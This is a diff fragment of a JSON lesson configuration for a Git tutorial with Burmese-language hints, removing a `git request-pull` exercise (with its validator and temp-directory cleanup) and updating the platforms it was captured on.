-        "predictPromptMy": "`git request-pull` သည် upstream နှင့် သင့် branch ကြား ကွာခြားချက် summary ကို ထုတ်ပေးမည်လား။",
-        "expect": [
-          {
-            "kind": "contains",
-            "value": "PULL_REQUEST_OK",
-            "hintMy": "PULL_REQUEST_OK ထွက်ရမည်။"
-          }
-        ],
-        "gate": {
-          "validator": "contains:PULL_REQUEST_OK",
-          "failHintMy": "Request-pull output မထွက်ပါ။",
-          "passTraceMy": "Gate pass — request-pull summary ကို စစ်ဆေးပြီးပါပြီ။"
-        },
-        "traceId": "trace.git.patch",
-        "animation": {
-          "scene": "GitCommitGraph2D",
-          "phases": [
-            "shell-parse",
-            "evidence"
-          ]
-        },
-        "cleanup": [
-          "rm -rf /tmp/lt_git_patch"
-        ],
-        "capturedOn": "Rocky Linux 9/10",
+        "capturedOn": "Rocky Linux 9/10 & macOS Git 2.43+",
         "beyondBook": true
       }
     ]
